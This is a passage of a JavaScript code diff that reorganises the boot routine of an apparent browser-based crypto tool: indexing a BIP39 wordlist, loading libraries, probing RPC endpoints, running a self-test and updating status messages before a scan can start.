-      $('hint').textContent = 'Wordlist invalid — see event log.';
-      return;
-    }
+    if (!indexWords()){ $('hint').textContent = 'Wordlist invalid — see event log.'; return; }
     log(`wordlist ${BIP39.length} entries indexed, 8 anchors OK`, 'BOOT', 'g');
 
-    $('hint').textContent = 'Loading crypto libraries (may take 5–20 s on slow networks)…';
-    try {
-      S.libs = await loadLibs();
-    } catch(e){
+    $('hint').textContent = 'Loading crypto libraries…';
+    try { S.libs = await loadLibs(); }
+    catch(e){
       $('hint').textContent = 'Crypto libs failed to load — network/CDN blocked. See event log.';
       log('boot: libs failed: ' + e.message, 'BOOT', 'e');
       return;
     }
 
+    $('hint').textContent = 'Probing RPC reachability…';
+    await probeEndpoints();
+
     $('hint').textContent = 'Running self-test…';
     await selfTest();
 
-    // selfTest already sets hint based on S.ready — no extra line needed here.
     log('boot complete: ' + (S.ready ? 'READY' : 'FAILED'), 'BOOT', S.ready ? 'g' : 'e');
+    $('hint').textContent = S.ready
+      ? 'Verified. Ready — click START SCAN.'
+      : 'Self-test failed — see event log.';
+
+    renderLive();
+    setInterval(renderLive, 400);
   } catch(e){
     $('hint').textContent = 'Boot crashed: ' + e.message;
     log('boot crashed: ' + e.message, 'BOOT', 'e');
